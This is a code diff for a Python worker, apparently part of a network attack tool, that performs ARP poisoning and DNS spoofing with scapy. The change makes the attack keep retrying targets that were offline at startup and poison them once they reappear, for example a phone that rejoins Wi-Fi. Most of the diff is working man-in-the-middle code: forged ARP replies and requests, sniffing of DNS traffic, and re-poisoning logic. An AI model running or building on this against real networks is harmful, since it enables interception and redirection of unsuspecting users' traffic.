@@ -99,6 +99,7 @@ class ArpDnsParams:
     ipv6_address: str = ""
     arp_interval_s: float = 2.0
     mac_recheck_interval_s: float = 30.0
+    pending_recheck_interval_s: float = 5.0
 
     @property
     def target_ips(self) -> set[str]:
@@ -175,27 +176,20 @@ def run_arp_dns_attack(
 
     target_macs: dict[str, str] = {}
     poisons: dict[str, list[object]] = {}
+    # Targets that were offline/sleeping at startup (a phone in airplane mode,
+    # for example) are kept pending and retried instead of being dropped for
+    # the whole attack. Re-discovering it later must not require a restart.
+    pending: dict[str, str] = {}
+    ever_poisoned: set[str] = set()
     skipped: list[str] = []
-    for target_ip, target_mac in params.targets:
-        try:
-            observed = resolve_mac(params.iface, target_ip)
-        except WorkerError as exc:
-            skipped.append(f"{target_ip}: {exc}")
-            continue
-        if observed != target_mac.lower():
-            skipped.append(
-                f"{target_ip}: MAC changed expected {target_mac} observed {observed}"
-            )
-            continue
-        target_macs[target_ip] = target_mac.lower()
-    if not target_macs:
-        raise WorkerError("no reachable targets: " + "; ".join(skipped or ["none"]))
-    if skipped:
-        print(
-            f"[arp_dns] skipped unreachable/changed target(s): {'; '.join(skipped)}",
-            flush=True,
-        )
-    for ip, mac in target_macs.items():
+    domain = params.domain.rstrip(".").lower()
+
+    def activate(ip: str, mac: str) -> None:
+        mac = mac.lower()
+        if ip in target_macs:
+            return
+        target_macs[ip] = mac
+        ever_poisoned.add(ip)
         # Send both an unsolicited reply and a forged request: some stacks
         # ignore unsolicited replies for an existing entry but still update the
         # sender mapping on an ARP request.
@@ -217,8 +211,35 @@ def run_arp_dns_attack(
                 hwsrc=attacker_mac,
             ),
         ]
-    domain = params.domain.rstrip(".").lower()
-    target_ips = set(target_macs)
+
+    for target_ip, target_mac in params.targets:
+        expected_mac = target_mac.lower()
+        try:
+            observed = resolve_mac(params.iface, target_ip, timeout_s=1.0)
+        except WorkerError as exc:
+            pending[target_ip] = expected_mac
+            skipped.append(f"{target_ip}: {exc}")
+            continue
+        if observed != expected_mac:
+            pending[target_ip] = expected_mac
+            skipped.append(
+                f"{target_ip}: MAC changed expected {expected_mac} observed {observed}"
+            )
+            continue
+        activate(target_ip, expected_mac)
+    if not target_macs:
+        print(
+            "[arp_dns] no targets reachable yet; will keep retrying: "
+            + "; ".join(skipped or ["none"]),
+            flush=True,
+        )
+    elif skipped:
+        print(
+            f"[arp_dns] skipped unreachable/changed target(s) (will retry): "
+            f"{'; '.join(skipped)}",
+            flush=True,
+        )
+    all_target_ips = sorted({ip for ip, _ in params.targets})
 
     def handle(packet) -> None:
         if stop_event.is_set():
@@ -228,8 +249,20 @@ def run_arp_dns_attack(
         # reply to their solicited who-has request.
         if packet.haslayer(scapy["ARP"]) and packet.haslayer(scapy["Ether"]):
             arp = packet[scapy["ARP"]]
+            arp_src_ip = str(arp.psrc)
+            arp_src_mac = str(arp.hwsrc).lower()
+            if pending.get(arp_src_ip) == arp_src_mac:
+                # The pending device is awake and using its IP (e.g. it just
+                # rejoined Wi-Fi). Validate its MAC before poisoning it.
+                pending.pop(arp_src_ip, None)
+                activate(arp_src_ip, arp_src_mac)
+                print(
+                    f"[arp_dns] target now reachable: {arp_src_ip} ({arp_src_mac}); "
+                    "poisoning",
+                    flush=True,
+                )
             if int(arp.op) == 1 and str(arp.pdst) == params.gateway_ip:
-                requester_ip = str(arp.psrc)
+                requester_ip = arp_src_ip
                 requester_mac = str(packet[scapy["Ether"]].src).lower()
                 if requester_ip in target_macs:
                     forged = (
@@ -310,13 +343,15 @@ def run_arp_dns_attack(
 
     sniffer = scapy["AsyncSniffer"](
         iface=params.iface,
-        filter=" or ".join(f"host {ip}" for ip in target_ips) + " or udp port 53 or arp",
+        filter=" or ".join(f"host {ip}" for ip in all_target_ips)
+        + " or udp port 53 or arp",
         prn=handle,
         store=False,
     )
     sniffer.start()
     last_send = 0.0
     last_mac_check = time.monotonic()
+    last_pending_check = 0.0
     try:
         while not stop_event.is_set():
             now = time.monotonic()
@@ -326,6 +361,29 @@ def run_arp_dns_attack(
                         scapy["sendp"](poison, iface=params.iface, verbose=False)
                 last_send = now
                 heartbeat()
+            if pending and now - last_pending_check >= params.pending_recheck_interval_s:
+                for target_ip, expected_mac in list(pending.items()):
+                    try:
+                        observed = resolve_mac(
+                            params.iface, target_ip, timeout_s=0.5
+                        )
+                    except WorkerError:
+                        continue
+                    if observed != expected_mac:
+                        print(
+                            f"[arp_dns] pending target {target_ip} MAC changed "
+                            f"expected {expected_mac} observed {observed}; not poisoning",
+                            flush=True,
+                        )
+                        continue
+                    pending.pop(target_ip, None)
+                    activate(target_ip, expected_mac)
+                    print(
+                        f"[arp_dns] target now reachable: {target_ip} ({expected_mac}); "
+                        "poisoning",
+                        flush=True,
+                    )
+                last_pending_check = now
             if now - last_mac_check >= params.mac_recheck_interval_s:
                 for target_ip, expected_mac in list(target_macs.items()):
                     try:
@@ -333,9 +391,10 @@ def run_arp_dns_attack(
                     except WorkerError as exc:
                         target_macs.pop(target_ip, None)
                         poisons.pop(target_ip, None)
-                        target_ips.discard(target_ip)
+                        pending[target_ip] = expected_mac
                         print(
-                            f"[arp_dns] target {target_ip} unreachable on recheck: {exc}",
+                            f"[arp_dns] target {target_ip} unreachable on recheck: {exc}; "
+                            "will retry",
                             flush=True,
                         )
                         continue
@@ -344,8 +403,6 @@ def run_arp_dns_attack(
                             f"target {target_ip} MAC changed to {observed}; stopping "
                             "before poisoning a different device"
                         )
-                if not target_macs:
-                    raise WorkerError("no reachable targets remain")
                 last_mac_check = now
             stop_event.wait(0.5)
             heartbeat()
@@ -354,7 +411,11 @@ def run_arp_dns_attack(
             sniffer.stop()
         except Exception:  # noqa: BLE001 - cleanup best effort
             pass
-        for target_ip, target_mac in target_macs.items():
+        expected_by_ip = {ip: mac.lower() for ip, mac in params.targets}
+        for target_ip in ever_poisoned:
+            target_mac = expected_by_ip.get(target_ip, target_macs.get(target_ip, ""))
+            if not target_mac:
+                continue
             try:
                 arp_restore(
                     params.iface,
